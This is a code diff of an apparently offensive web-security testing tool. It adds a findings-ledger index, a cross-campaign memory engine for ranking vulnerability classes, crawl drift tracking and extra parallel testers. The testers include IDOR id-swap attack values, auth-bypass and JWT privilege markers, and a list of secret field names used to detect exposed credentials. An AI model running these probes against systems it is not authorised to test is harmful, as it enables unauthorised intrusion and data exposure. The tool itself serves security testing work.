+        # auto-routed hypothesis-run directives carry their exact argv (--id)
+        routed = dv.get("argv") or []
+        if routed:
+            return [sys.executable, sm] + [str(a) for a in routed]
     if argv is None:
         return None
     return [sys.executable] + [str(a) for a in argv]
@@ -2858,6 +3324,95 @@ def _ledger_path(c) -> Path:
     return _camp(c) / "ledger.jsonl"
 
 
+# ── Sidecar helpers ──────────────────────────────────────────────────────────
+# The sidecar is an O(1) index over ledger.jsonl: a dedupe -> id map plus the
+# tail hash, max id number, row count and the ledger size/mtime it was built
+# from. Validated against the ledger's stat, it lets a NEW finding append one
+# hash-chained line (O(1)) instead of reading/re-hashing/rewriting every row.
+# Missing/corrupt/out-of-band-changed state -> graceful O(n) fallback.
+
+SIDECAR_VERSION = 2
+
+
+def _sidecar_path(c) -> Path:
+    return Path(f"{_ledger_path(c)}.sidecar.json")
+
+
+def _sidecar_load(c) -> dict | None:
+    """Load the sidecar index. Returns None if missing, corrupt, or wrong version."""
+    sp = _sidecar_path(c)
+    try:
+        raw = json.loads(sp.read_text(errors="replace"))
+    except (OSError, json.JSONDecodeError):
+        return None
+    if not isinstance(raw, dict) or raw.get("version") != SIDECAR_VERSION:
+        return None
+    required = {"dedupe_map", "tail_hash", "row_count", "max_num",
+                "ledger_size", "ledger_mtime_ns"}
+    if not required.issubset(raw):
+        return None
+    return raw
+
+
+def _sidecar_save(c, data: dict) -> None:
+    """Atomically write the sidecar index next to the ledger."""
+    sp = _sidecar_path(c)
+    sp.parent.mkdir(parents=True, exist_ok=True)
+    tmp = sp.with_name(sp.name + f".tmp.{os.getpid()}.{threading.get_ident()}")
+    tmp.write_text(json.dumps(data, ensure_ascii=False) + "\n")
+    try:
+        os.chmod(tmp, 0o600)
+    except OSError:
+        pass
+    os.replace(tmp, sp)
+
+
+def _id_num(rid) -> int:
+    m = re.search(r"(\d+)$", str(rid or ""))
+    return int(m.group(1)) if m else 0
+
+
+def _build_sidecar(rows: list[dict], ld: Path) -> dict:
+    """Build a full sidecar index from ledger rows (after a full rewrite)."""
+    dedupe_map: dict[str, str] = {}
+    tail_hash = ""
+    max_num = 0
+    for r in rows:
+        key = r.get("dedupe") or _dedupe_key(
+            r.get("cls", ""), r.get("asset", ""), r.get("title", ""))
+        dedupe_map[key] = r.get("id", "")
+        tail_hash = r.get("hash", "")
+        max_num = max(max_num, _id_num(r.get("id")))
+    try:
+        st = ld.stat()
+        size, mtime_ns = st.st_size, st.st_mtime_ns
+    except OSError:
+        size, mtime_ns = 0, 0
+    return {
+        "version": SIDECAR_VERSION,
+        "dedupe_map": dedupe_map,
+        "tail_hash": tail_hash,
+        "row_count": len(rows),
+        "max_num": max_num,
+        "ledger_size": size,
+        "ledger_mtime_ns": mtime_ns,
+        "generated": _now(),
+    }
+
+
+def _sidecar_fresh(c, sidecar: dict | None) -> bool:
+    """True when the sidecar matches the ledger on disk (size + mtime_ns)."""
+    if sidecar is None:
+        return False
+    ld = _ledger_path(c)
+    try:
+        st = ld.stat()
+    except OSError:
+        return False
+    return (st.st_size == sidecar.get("ledger_size")
+            and st.st_mtime_ns == sidecar.get("ledger_mtime_ns"))
+
+
 def _ledger_read_unlocked(ld: Path) -> tuple[list[dict], list[str]]:
     rows, errors = [], []
     if not ld.exists():
@@ -2926,7 +3481,64 @@ def _ledger_mutate(c, fn):
         _ledger_rehash(rows)
         _atomic_write(ld, "\n".join(json.dumps(r, ensure_ascii=False) for r in rows) + "\n",
                       mode=0o600)
+        _sidecar_save(c, _build_sidecar(rows, ld))
     return result
+
+
+def _ledger_append_fast(c, title, cls, asset, severity, proof, cwe=None,
+                       cvss=None, attack=None, wstg=None, **kw) -> dict | None:
+    """Append a NEW finding in O(1): trust the sidecar (validated by ledger
+    size+mtime), dedupe via its map, chain one line onto its tail hash, and
+    append only that line. Returns None when the full O(n) rewrite path must
+    run (duplicate evidence attach, stale/missing sidecar, or ledger absent)."""
+    ld = _ledger_path(c)
+    with _file_lock(ld):
+        sc = _sidecar_load(c)
+        if not _sidecar_fresh(c, sc) or not ld.exists():
+            return None
+        key = _dedupe_key(cls, asset, title)
+        if key in sc.get("dedupe_map", {}):
+            return None  # duplicate -> full path attaches evidence to the row
+        status, conf, reason = _evidence_gate(proof)
+        force_status = kw.get("force_status")
+        if force_status and force_status.lower() != "confirmed":
+            status, conf = force_status.lower(), 0.4
+        # _entry_new derives the next id from the rows it is given; give it a
+        # one-row shim built from the sidecar's max id number.
+        entry = _entry_new([{"id": f"SPY-{int(sc.get('max_num', 0))}"}],
+                           title, cls, asset, severity, proof, cwe,
+                           cvss, attack, wstg, **kw)
+        entry["prev"] = sc.get("tail_hash", "")
+        entry["hash"] = _entry_hash(entry)
+        line = (json.dumps(entry, ensure_ascii=False) + "\n").encode("utf-8")
+        fd = os.open(str(ld), os.O_WRONLY | os.O_CREAT | os.O_APPEND, 0o600)
+        try:
+            buf = memoryview(line)
+            while buf:
+                buf = buf[os.write(fd, buf):]
+            try:
+                os.fsync(fd)
+            except OSError:
+                pass
+        finally:
+            os.close(fd)
+        # refresh the sidecar incrementally from the appended row
+        sc = dict(sc)
+        sc["dedupe_map"] = {**sc.get("dedupe_map", {}), key: entry["id"]}
+        sc["tail_hash"] = entry["hash"]
+        sc["row_count"] = int(sc.get("row_count", 0)) + 1
+        sc["max_num"] = max(int(sc.get("max_num", 0)), _id_num(entry["id"]))
+        try:
+            st = ld.stat()
+            sc["ledger_size"], sc["ledger_mtime_ns"] = st.st_size, st.st_mtime_ns
+        except OSError:
+            pass
+        sc["generated"] = _now()
+        _sidecar_save(c, sc)
+    if not _is_lab(asset):
+        _priors_learn(cls, 1 if entry["status"] == "CONFIRMED" else 0, 1)
+    return {"entry": entry, "duplicate": False, "reason": reason,
+            "status": entry["status"], "confidence": entry["confidence"]}
 
 
 def _ledger_integrity(c) -> list[str]:
@@ -3152,6 +3764,10 @@ def _ledger_register(c, title, cls, asset, severity=None, proof="", cwe=None,
         return {"entry": entry, "duplicate": bool(dup), "dry_run": True,
                 "status": entry.get("status"), "confidence": entry.get("confidence"),
                 "reason": _evidence_gate(proof)[2]}
+    fast = _ledger_append_fast(c, title, cls, asset, severity, proof, cwe,
+                               cvss, attack, wstg, **kw)
+    if fast is not None:
+        return fast
     _ledger_mutate(c, mutate)
     return result
 
@@ -3807,6 +4423,12 @@ def cmd_gate(args):
     payload = {"target": args.target, "confirmed": False, "diff": [],
                "baseline": _gate_brief(g1), "attack": _gate_brief(g2),
                "reason": "responses identical"}
+    # negative-result telemetry for MNEMOSYNE (the probe was executed and
+    # produced no differential — a future hypothesis on this asset+class is
+    # de-prioritized; never a ledger row, no speculation)
+    _event(args.target, "gate.negative", title[:100], cls=args.cls,
+           method=f"gate:{method}:{urllib.parse.urlsplit(args.url).path or '/'}",
+           asset=args.url, reason="responses identical")
     if _json_mode(args):
         _emit(args, payload)
     else:
@@ -4176,7 +4798,7 @@ def cmd_context(args):
     return 0
 
 
-# ── 3.6 the 18 parallel sub-testers ───────────────────────────────────────────
+# ── 3.6 the 20 parallel sub-testers ───────────────────────────────────────────
 
 def _t_requests_removed():  # removed — differential requests are built in run_tester
     pass
@@ -4184,7 +4806,8 @@ def _t_requests_removed():  # removed — differential requests are built in run
 
 TESTERS = [
     {"name": "IDOR", "cls": "IDOR",
-     "params": ("id", "org_id", "user_id", "account_id", "order_id", "doc_id"),
+     "params": ("id", "uid", "uuid", "org_id", "tenant_id", "user_id",
+                "account_id", "order_id", "doc_id", "device_id", "record_id"),
      "attacks": lambda v: (["foreign", f"{v}+1", "0", "-1", f"{v}-1", "999999"]
                            + ([str(int(v) + 1), str(int(v) - 1)]
                               if v.isdigit() else [])),
@@ -4339,7 +4962,7 @@ TESTERS = [
 
 
 def _demo_replica():
-    """A lab-bound vulnerable replica (like dojo's): the 18 testers have something
+    """A lab-bound vulnerable replica (like dojo's): the 20 testers have something
     REAL to strike with zero setup. 127.0.0.1 only, self-terminating."""
     from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
     state = {"replay_hits": 0}
@@ -4537,11 +5160,24 @@ def _tester_verdict(t: dict, payload: str, b: dict, a: dict) -> tuple[bool, bool
         return True, False, "differential without internal-content evidence"
     if name == "AUTHN":
         if any(s in low for s in ('"authenticated": true', '"bypass": true',
-                                  '"admin": true', '"role": "admin"')):
+                                  '"admin": true', '"role": "admin"',
+                                  '"verified": true')):
             return True, True, "authentication bypass marker"
         return True, False, "differential without auth-bypass evidence"
+    if name == "JWT":
+        for s in ('"admin": true', '"role": "admin"', '"is_admin": true'):
+            if s in low:
+                return True, True, "privileged claim accepted from the token"
+        return True, False, "differential without privileged-claim evidence"
+    if name == "SESSION":
+        for s in ('"role": "admin"', '"admin": true', '"is_admin": true'):
+            if s in low:
+                return True, True, "privileged state reached by swapping the session id"
+        return True, False, "differential without privilege evidence"
     if name == "IDOR":
-        if reflected and any(s in low for s in ('"org"', '"user_id"', '"email"',
+        if reflected and any(s in low for s in ('"org"', '"uid"', '"uuid"',
+                                                '"user_id"', '"email"',
+                                                '"tenant_id"', '"device_id"',
                                                 '"account_id"', '"order_id"')):
             return True, True, "foreign object id echoed in the body"
         if reflected and any(s in low for s in ("customer-", "user-", "tenant-",
@@ -4554,6 +5190,22 @@ def _tester_verdict(t: dict, payload: str, b: dict, a: dict) -> tuple[bool, bool
             # two 200s naming DIFFERENT object content on adjacent ids — the
             # object-swap echo (the response names the principal it served)
             return True, True, "object content changed on the swapped id"
+        # v8.3 Phase 3 — generic sensitive-object evidence (the BOUNDARY/HWDEV
+        # shape): the baseline at the enumerated id returns a secret-bearing
+        # object (master_key/api_key/password/...) while the swapped id returns
+        # a different, non-sensitive object. No range-specific key names are
+        # required — the sensitive field class is the decisive evidence.
+        sensitive_keys = ('"master_key"', '"api_key"', '"secret_key"',
+                          '"private_key"', '"client_secret"', '"access_token"',
+                          '"refresh_token"', '"session_token"', '"password"',
+                          '"password_hash"', '"ssn"', '"credit_card"',
+                          '"admin_key"', '"signing_key"')
+        b_low = (b["body"] or "").lower()
+        if (b["status"] == 200 and a["status"] == 200
+                and any(s in b_low for s in sensitive_keys)
+                and not any(s in low for s in sensitive_keys)):
+            return True, True, ("sensitive object content served at the "
+                                "original id (swapped id returned a different object)")
         return True, False, "differential without foreign-object evidence"
     if name == "AUTHZ":
         for s in ('"role": "admin"', '"is_admin": true', "admin-panel",
@@ -4855,27 +5507,95 @@ def _priors():
         return {}
 
 
-def _prior_order(cls_list):
+def _mnemosyne_profile(target, ctx=None, tested_classes=None,
+                       confirmed_classes=None):
+    """MNEMOSYNE auto-boost profile (v8.3): detect target archetypes, pull
+    cross-campaign class boosts, co-occurrence hints from classes already
+    CONFIRMED in this engagement, and negative-result priors. Read-only and
+    fail-open: no index DB / any error = empty profile."""
+    try:
+        if ctx is None:
+            ctx = _load_json(_camp(target) / "context.json", {})
+        return me.target_memory(_root(), ctx or {}, tested_classes,
+                                confirmed_classes=confirmed_classes)
+    except Exception:
+        return {"archetypes": [], "memory_boost": [],
+                "cooccurrence_boost": [], "negative_results": [],
+                "co_occurrence": []}
+
+
+def _prior_order(cls_list, memory=None):
     """Order classes by prior hit-rate (desc), untrained classes in the middle.
     v7.6.3 TIME DECAY: stale priors pull toward the neutral 0.5 with a 30-day
     half-life — old evidence keeps its voice but stops shouting; fresh
-    evidence keeps full weight."""
+    evidence keeps full weight.
+
+    v8.3 PHASE 2+3: when a MNEMOSYNE profile is supplied, cross-campaign memory
+    boosts classes with high historical scores on matching archetypes,
+    co-occurrence hints from classes already confirmed in this engagement
+    raise their historical successors, and classes carrying negative-result
+    priors are de-prioritized."""
     pr = _priors()
     now = time.time()
+    boosts: dict[str, float] = {}
+    boost_max = 0.0
+    co_counts: dict[str, float] = {}
+    co_max = 0.0
+    neg_counts: dict[str, int] = {}
+    if isinstance(memory, dict):
+        for b in (memory.get("memory_boost") or []):
+            if not isinstance(b, dict):
+                continue
+            cls = str(b.get("class", "")).upper()
+            if cls:
+                try:
+                    boosts[cls] = max(boosts.get(cls, 0.0),
+                                      float(b.get("score") or 0.0))
+                except (TypeError, ValueError):
+                    continue
+        boost_max = max(boosts.values()) if boosts else 0.0
+        for b in (memory.get("cooccurrence_boost") or []):
+            if not isinstance(b, dict):
+                continue
+            cls = str(b.get("class", "")).upper()
+            if not cls:
+                continue
+            try:
+                cnt = float(b.get("count") or 0.0)
+            except (TypeError, ValueError):
+                continue
+            if cnt > 0:
+                co_counts[cls] = co_counts.get(cls, 0.0) + cnt
+        co_max = max(co_counts.values()) if co_counts else 0.0
+        for n in (memory.get("negative_results") or []):
+            if isinstance(n, dict):
+                cls = str(n.get("cls", "")).upper()
+                if cls:
+                    neg_counts[cls] = neg_counts.get(cls, 0) + 1
 
     def rate(c):
         d = pr.get(c)
         if not d or not d.get("runs"):
-            return 0.5          # unknown — middle
-        r = d["hits"] / d["runs"]
-        last = d.get("last")
-        if last:
-            try:
-                age_d = (now - datetime.fromisoformat(last).timestamp()) / 86400.0
-                decay = 0.5 ** (max(0.0, age_d) / 30.0)
-                r = r * decay + 0.5 * (1.0 - decay)
-            except Exception:
-                pass
+            r = 0.5          # unknown — middle
+        else:
+            r = d["hits"] / d["runs"]
+            last = d.get("last")
+            if last:
+                try:
+                    age_d = (now - datetime.fromisoformat(last).timestamp()) / 86400.0
+                    decay = 0.5 ** (max(0.0, age_d) / 30.0)
+                    r = r * decay + 0.5 * (1.0 - decay)
+                except Exception:
+                    pass
+        if memory:
+            key = str(c).upper()
+            if boost_max > 0:
+                r = 0.65 * r + 0.35 * (boosts.get(key, 0.0) / boost_max)
+            if co_max > 0 and key in co_counts:
+                r = min(1.0, r + 0.25 * (co_counts[key] / co_max))
+            n = neg_counts.get(key, 0)
+            if n:
+                r *= 0.5 ** min(n, 3)
         return r
     return sorted(cls_list, key=lambda c: -rate(c))
 
@@ -4919,6 +5639,109 @@ def cmd_memory(args):
         print(f"  {row['at'][:10]}  {row['kind']:10s} confirmed={row.get('confirmed', [])}")
     print(f"  known classes: {', '.join(mem.get('classes', [])) or '—'}")
     return 0
+
+
+def cmd_mnemosyne(args) -> int:
+    """MNEMOSYNE — v8.3.0: cross-campaign memory engine.
+
+    Builds an index of all campaigns into a SQLite-backed memory store,
+    queries by target archetype, reports memory boost (untested high-hit
+    classes), and tracks technique decay."""
+    home = _root()
+    action = args.action
+
+    if action == "build":
+        r = me.index_campaigns(home, dry_run=args.dry_run)
+        if _json_mode(args):
+            _emit(args, r)
+        else:
+            print(f"═══ MNEMOSYNE BUILD ═══")
+            print(f"  campaigns indexed: {r['indexed']}")
+            print(f"  findings inserted: {r['findings_inserted']}")
+            print(f"  negatives recorded: {r['negatives_inserted']}")
+            print(f"  DB: {me._db_path(home)}")
+        return 0
+
+    if action == "query":
+        archetypes = [a.strip() for a in (args.archetypes or "").split(",") if a.strip()]
+        classes = [c.strip() for c in (args.classes or "").split(",") if c.strip()] if args.classes else None
+        if not archetypes:
+            print("✗ mnemosyne query requires --archetypes", file=sys.stderr)
+            return 2
+        r = me.query_memory(home, archetypes, classes, args.min_confidence)
+        if _json_mode(args):
+            _emit(args, r)
+        else:
+            print(f"═══ MNEMOSYNE QUERY — archetypes: {', '.join(archetypes)} ═══")
+            if r.get("top_classes_by_hit_rate"):
+                print(f"  top confirmed findings:")
+                for f in r["top_classes_by_hit_rate"][:10]:
+                    print(f"    [{f['cls']}] {f['title'][:60]} (conf={f.get('confidence', '?')})")
+            if r.get("memory_boost"):
+                print(f"  memory boost (untested, by historical score):")
+                for b in r["memory_boost"][:8]:
+                    print(f"    {b['class']:20s} hits={b['historical_hits']:3d}  camps={b['campaigns']:3d}  score={b['score']:.1f}")
+            if r.get("co_occurrence"):
+                print(f"  top co-occurrence pairs:")
+                for c in r["co_occurrence"][:5]:
+                    print(f"    {c['cls1']} + {c['cls2']} → {c['cnt']}x together")
+            if r.get("negative_results"):
+                print(f"  negative results (avoid repeating failed probes):")
+                for n in r["negative_results"][:5]:
+                    print(f"    [{n['cls']}] {n.get('method','')} on {n.get('asset','?')}")
+        return 0
+
+    if action == "report":
+        if not args.target:
+            print("✗ mnemosyne report requires --target", file=sys.stderr)
+            return 2
+        ctx = me._load_context(home, args.target)
+        archetypes = me.detect_archetypes(ctx)
+        r = me.query_memory(home, archetypes)
+        try:
+            led = me._load_ledger(home, args.target)
+            confirmed = sorted({str(x.get("cls", "")).upper()
+                                for x in led
+                                if str(x.get("status", "")).upper() == "CONFIRMED"})
+            tm = me.target_memory(home, ctx,
+                                  tested_classes=[x.get("cls") for x in led],
+                                  confirmed_classes=confirmed)
+            r["cooccurrence_boost"] = tm.get("cooccurrence_boost", [])
+            if tm.get("negative_results"):
+                r["negative_results"] = tm["negative_results"]
+        except Exception:
+            r.setdefault("cooccurrence_boost", [])
+        if _json_mode(args):
+            _emit(args, r)
+        else:
+            print(f"═══ MNEMOSYNE REPORT — {args.target} ═══")
+            print(f"  detected archetypes: {', '.join(archetypes) or '(none)'}")
+            print(f"  top classes by hit rate:")
+            for f in (r.get("top_classes_by_hit_rate") or [])[:10]:
+                print(f"    [{f['cls']}] {f['title'][:60]} (conf={f.get('confidence', '?')})")
+            print(f"  memory boost (untested, by historical score):")
+            for b in (r.get("memory_boost") or [])[:8]:
+                print(f"    {b['class']:20s} hits={b['historical_hits']:3d}  camps={b['campaigns']:3d}  score={b['score']:.1f}")
+            for b in (r.get("cooccurrence_boost") or [])[:8]:
+                print(f"  co-occurrence hint: {b['class']:16s} follows "
+                      f"{','.join(b.get('via') or [])} ×{b['count']}")
+        return 0
+
+    if action == "decay":
+        r = me.decay_report(home)
+        if _json_mode(args):
+            _emit(args, r)
+        else:
+            print(f"═══ MNEMOSYNE DECAY REPORT ═══")
+            for t in r.get("technique_decay", [])[:15]:
+                status = "WARM" if t["decay_weight"] >= 0.7 else "COLD" if t["decay_weight"] >= 0.4 else "FROZEN"
+                print(f"  {t['class']:20s} hits={t['total_hits']:4d}  camps={t['campaigns']:2d}  decay={t['decay_weight']:.1f} [{status}]")
+            cold = r.get("cold_classes", [])
+            if cold:
+                print(f"  ⚠ {len(cold)} cold class(es) — decay_weight <= 0.5, consider re-testing")
+        return 0
+
+    return 2
 
 
 def cmd_attack(args) -> int:
@@ -5596,6 +6419,48 @@ _FORM_ACTION_RE = re.compile(r'<form[^>]+action=[\'"]([^\'"]{2,200})[\'"]', re.I
 _PAGE_CAP = 20
 
 
+def _surface_diff(old: dict | None, new: dict) -> dict:
+    """PURE surface-drift diff between two crawl states (v8.3 Phase 3).
+    Compares endpoint paths, per-path params, and POST forms; returns the
+    added/removed sets plus a `changed` boolean and `baseline` on first run."""
+    def _emap(state):
+        out: dict[str, list[str]] = {}
+        for e in (state or {}).get("endpoints") or []:
+            if not isinstance(e, dict):
+                continue
+            path = str(e.get("path") or "").strip()
+            if not path:
+                continue
+            out[path] = sorted(set(str(x) for x in (e.get("params") or [])))
+        return out
+
+    old_map, new_map = _emap(old), _emap(new)
+    old_pairs = {(p, q) for p, ps in old_map.items() for q in ps}
+    new_pairs = {(p, q) for p, ps in new_map.items() for q in ps}
+    old_posts = set((old or {}).get("post_forms") or [])
+    new_posts = set((new or {}).get("post_forms") or [])
+    added_ep = sorted(set(new_map) - set(old_map))
+    removed_ep = sorted(set(old_map) - set(new_map))
+    added_params = sorted([p, q] for p, q in (new_pairs - old_pairs))
+    removed_params = sorted([p, q] for p, q in (old_pairs - new_pairs))
+    added_posts = sorted(new_posts - old_posts)
+    removed_posts = sorted(old_posts - new_posts)
+    baseline = old is None
+    changed = (False if baseline else
+               bool(added_ep or removed_ep or added_params or removed_params
+                    or added_posts or removed_posts))
+    return {
+        "baseline": baseline,
+        "changed": changed,
+        "added_endpoints": added_ep,
+        "removed_endpoints": removed_ep,
+        "added_params": [{"path": p, "param": q} for p, q in added_params],
+        "removed_params": [{"path": p, "param": q} for p, q in removed_params],
+        "added_post_forms": added_posts,
+        "removed_post_forms": removed_posts,
+    }
+
+
 def cmd_crawl(args):
     """THE SURFACE ENGINE (HackBrowser-equivalent, stdlib): same-origin BFS
     crawl → links · forms · query params · JS-mined API paths → the session
@@ -5668,6 +6533,7 @@ def cmd_crawl(args):
     endpoint_rows = []
     camp = _camp(args.target)
     _ensure_campaign(args.target)
+    old_crawl = _load_json(camp / "crawl-state.json", None)
     ctx = _load_json(camp / "context.json", {"endpoints": [], "roles": [],
                                              "credentials": [], "functions": []})
     for path in sorted(eps):
@@ -5681,14 +6547,38 @@ def cmd_crawl(args):
     tmp = camp / "context.json.tmp"
     tmp.write_text(json.dumps(ctx, indent=2) + "\n")
     _os.replace(tmp, camp / "context.json")
+    new_state = {"target": args.target, "base": base, "pages": pages,
+                 "endpoints": endpoint_rows, "post_forms": sorted(set(post_forms)),
+                 "depth": depth, "at": _now()}
+    drift = _surface_diff(old_crawl, new_state)
+    new_state["diff"] = drift
     (camp / "crawl-state.json").write_text(json.dumps(
-        {"target": args.target, "base": base, "pages": pages,
-         "endpoints": endpoint_rows, "post_forms": sorted(set(post_forms)),
-         "depth": depth, "at": _now()}, indent=2) + "\n")
+        new_state, indent=2) + "\n")
+    # append the snapshot to the surface-drift history (one JSON line per crawl)
+    try:
+        with open(camp / "crawl-history.jsonl", "a", encoding="utf-8") as hf:
+            hf.write(json.dumps({
+                "at": new_state["at"], "base": base, "pages": pages,
+                "endpoints": len(endpoint_rows),
+                "params": len({q for e in endpoint_rows for q in e["params"]}),
+                "diff": drift,
+            }, separators=(",", ":")) + "\n")
+    except OSError:
+        pass
+    if drift["baseline"]:
+        _event(args.target, "surface.baseline",
+               f"first surface map: {len(endpoint_rows)} endpoint(s)")
+    elif drift["changed"]:
+        _event(args.target, "surface.drift",
+               f"+{len(drift['added_endpoints'])} endpoint(s), "
+               f"-{len(drift['removed_endpoints'])}, "
+               f"+{len(drift['added_params'])} param(s), "
+               f"-{len(drift['removed_params'])}")
     payload = {"target": args.target, "base": base, "pages_crawled": pages,
                "urls_seen": len(seen), "endpoints": len(endpoint_rows),
                "post_forms": len(set(post_forms)),
                "params": sorted({p for e in endpoint_rows for p in e["params"]}),
+               "diff": drift, "drifted": drift["changed"],
                "context_updated": True}
     if json_mode:
         _emit(args, payload)
@@ -5699,13 +6589,101 @@ def cmd_crawl(args):
     for e in endpoint_rows[:15]:
         print(f"    · {e['skeleton'][:90]}" + (f"  [{','.join(e['params'][:6])}]"
                                                if e["params"] else ""))
+    if drift["baseline"]:
+        print("  ▸ drift: baseline snapshot recorded")
+    elif drift["changed"]:
+        print(f"  ▸ drift: +{len(drift['added_endpoints'])} endpoint(s) "
+              f"-{len(drift['removed_endpoints'])} · "
+              f"+{len(drift['added_params'])} param(s) "
+              f"-{len(drift['removed_params'])}")
+    else:
+        print("  ▸ drift: surface unchanged since the last crawl")
     print(f"  ▸ context.endpoints autofilled — testers now strike the mined surface")
+    return 0
+
+
+def cmd_drift(args):
+    """SURFACE DRIFT — the estate changed? Read cube of crawl snapshots and
+    report the newest diff (endpoints/params/post-forms added or removed)."""
+    camp = _camp(args.target)
+    hist_path = camp / "crawl-history.jsonl"
+    history = []
+    if hist_path.exists():
+        for line in hist_path.read_text(errors="replace").splitlines():
+            line = line.strip()
+            if not line:
+                continue
+            try:
+                row = json.loads(line)
+            except json.JSONDecodeError:
+                continue
+            if isinstance(row, dict):
+                history.append(row)
+    state = _load_json(camp / "crawl-state.json", {}) or {}
+    if not history and not state:
+        print(f"✗ no crawl state for '{args.target}' — run `crawl --target "
+              f"{args.target} --url <url>` first", file=sys.stderr)
+        return 2
+    last = history[-1] if history else {
+        "at": state.get("at"), "base": state.get("base"),
+        "endpoints": len(state.get("endpoints") or []),
+        "diff": state.get("diff") or _surface_diff(None, state),
+    }
+    limit = max(1, min(int(getattr(args, "limit", 20) or 20), 200))
+    drifts = [dict(h, changed=bool((h.get("diff") or {}).get("changed")))
+              for h in history if (h.get("diff") or {}).get("changed")]
+    payload = {
+        "target": args.target,
+        "base": state.get("base") or last.get("base"),
+        "snapshots": len(history),
+        "drift_events": len(drifts),
+        "latest": last,
+        "history": history[-limit:],
+        "recent_changes": drifts[-limit:],
+    }
+    if _json_mode(args):
+        _emit(args, payload)
+        return 0
+    print(f"═══ SURFACE DRIFT — '{args.target}' · {len(history)} snapshot(s) ═══")
+    d = last.get("diff") or {}
+    if d.get("baseline") and not history:
+        print("  (baseline only — no comparison yet)")
+    elif d.get("changed"):
+        for p in d.get("added_endpoints", []):
+            print(f"  + endpoint  {p}")
+        for p in d.get("removed_endpoints", []):
+            print(f"  - endpoint  {p}")
+        for x in d.get("added_params", []):
+            print(f"  + param     {x.get('path')} :: {x.get('param')}")
+        for x in d.get("removed_params", []):
+            print(f"  - param     {x.get('path')} :: {x.get('param')}")
+        for p in d.get("added_post_forms", []):
+            print(f"  + post form {p}")
+        for p in d.get("removed_post_forms", []):
+            print(f"  - post form {p}")
+    else:
+        print("  surface unchanged since the previous snapshot")
+    print(f"  drift events: {len(drifts)} · snapshots: {len(history)}")
     return 0
 
 
 def sp2_path(path):
     from urllib.parse import urlsplit
     return urlsplit(path).path or path
+
+
+# v8.3 Phase 3 — content-evidence classes: the proof is a CONTENT CLASS
+# (internal banner, passwd content, raw markup, interpreter error, executed
+# shell, privileged session id), so the baseline/attack direction is arbitrary
+# and a stable swapped pair is equally valid evidence. Privilege/identity
+# classes (AUTHN, AUTHZ, JWT, MASSASSIGN, BIZLOGIC) are NOT here: a legitimate
+# credential yielding admin in the "baseline" must never count as a bypass.
+_REVERSE_EVIDENCE = ("SSRF", "REDIRECT", "FILEATTACK", "XSS", "INJECTION",
+                     "FILEUPLOAD", "SESSION", "CRLF")
+# v8.3 Phase 3 — interpreter/reflection classes ALSO probe the RAW marker
+# (unencoded braces / markup): apps that read the raw query string only
+# evaluate or reflect the marker when it is not percent-encoded.
+_RAW_EVIDENCE = ("INJECTION", "XSS", "EVALBREAK")
 
 
 def cmd_testers(args):
@@ -5750,13 +6728,19 @@ def cmd_testers(args):
                 srv.shutdown()
             return 1
     timeout = max(1, min(int(getattr(args, "timeout", 8) or 8), 30))
-    results = {}
+    concurrency = max(1, min(int(getattr(args, "concurrency", 16) or 16), 64))
     if not json_mode:
-        print(f"═══ SPYDERMONKEY TESTERS — {len(TESTERS)} sub-testers in PARALLEL over {len(urls)} url(s) ═══")
+        print(f"═══ SPYDERMONKEY TESTERS — {len(TESTERS)} sub-testers in PARALLEL "
+              f"over {len(urls)} url(s) · concurrency={concurrency} ═══")
 
-    def run_tester(t):
-        from urllib.parse import urlsplit, parse_qsl, urlencode, urlunsplit
-        hits = []
+    from urllib.parse import urlsplit, parse_qsl, urlencode, urlunsplit
+
+    def _build_jobs(t):
+        """Build the tester's probe jobs (pure, no I/O). Each job performs one
+        serial probe sequence (baseline, control repeat, attack) and returns a
+        list of hit dicts. Jobs are dispatched to a shared bounded pool so
+        probe latency overlaps across URLs, params, payloads AND testers."""
+        jobs = []
         probed_roots: set = set()
         for u in urls:
             sp = urlsplit(u)
@@ -5765,39 +6749,48 @@ def cmd_testers(args):
             if t["name"] == "MASSASSIGN":
                 if not params:
                     continue
-                headers = {"Content-Type": "application/x-www-form-urlencoded"}
-                b1 = _http(base, "POST", data=urlencode(params), headers=headers,
-                           timeout=timeout)
-                b2 = _http(base, "POST", data=urlencode(params), headers=headers,
-                           timeout=timeout)
-                a = _http(base, "POST", data=urlencode(params) + t["extra"],
-                          headers=headers, timeout=timeout)
-                hit, decisive, reason = _tester_verdict(t, t["extra"], b1, a)
-                stable = (b1["status"], b1["sha256"]) == (b2["status"], b2["sha256"])
-                if not stable:
-                    decisive, reason = False, "unstable baseline across control repeats"
-                if hit:
-                    hits.append({"param": "body", "original": "+base fields",
-                                 "payload": t["extra"], "baseline": _gate_brief(b1),
-                                 "attack": _gate_brief(a), "url": u,
+
+                def job_massassign(_t=t, _u=u, _base=base, _params=params):
+                    headers = {"Content-Type": "application/x-www-form-urlencoded"}
+                    b1 = _http(_base, "POST", data=urlencode(_params), headers=headers,
+                               timeout=timeout)
+                    b2 = _http(_base, "POST", data=urlencode(_params), headers=headers,
+                               timeout=timeout)
+                    a = _http(_base, "POST", data=urlencode(_params) + _t["extra"],
+                              headers=headers, timeout=timeout)
+                    hit, decisive, reason = _tester_verdict(_t, _t["extra"], b1, a)
+                    stable = (b1["status"], b1["sha256"]) == (b2["status"], b2["sha256"])
+                    if not stable:
+                        decisive, reason = False, "unstable baseline across control repeats"
+                    if hit:
+                        return [{"param": "body", "original": "+base fields",
+                                 "payload": _t["extra"], "baseline": _gate_brief(b1),
+                                 "attack": _gate_brief(a), "url": _u,
                                  "decisive": decisive, "reason": reason,
-                                 "stable": stable})
+                                 "stable": stable}]
+                    return []
+
+                jobs.append(("serial", job_massassign))
                 continue
             if t["name"] == "CORS":
-                # v5.5.0 — the Origin-reflection differential: the baseline
-                # carries a neutral Origin, the attack a foreign one. The
-                # Origin header triggers no fetch — this probe is read-only.
-                origin = t["attacks"]("")[0]
-                b1 = _http(base, headers={"Origin": "https://baseline.probe.invalid"},
-                           timeout=timeout)
-                a = _http(base, headers={"Origin": origin}, timeout=timeout)
-                hit, decisive, reason = _tester_verdict(t, origin, b1, a)
-                if hit:
-                    hits.append({"param": "Origin", "original": "baseline.probe.invalid",
+                def job_cors(_t=t, _u=u, _base=base):
+                    # v5.5.0 — the Origin-reflection differential: the baseline
+                    # carries a neutral Origin, the attack a foreign one. The
+                    # Origin header triggers no fetch — this probe is read-only.
+                    origin = _t["attacks"]("")[0]
+                    b1 = _http(_base, headers={"Origin": "https://baseline.probe.invalid"},
+                               timeout=timeout)
+                    a = _http(_base, headers={"Origin": origin}, timeout=timeout)
+                    hit, decisive, reason = _tester_verdict(_t, origin, b1, a)
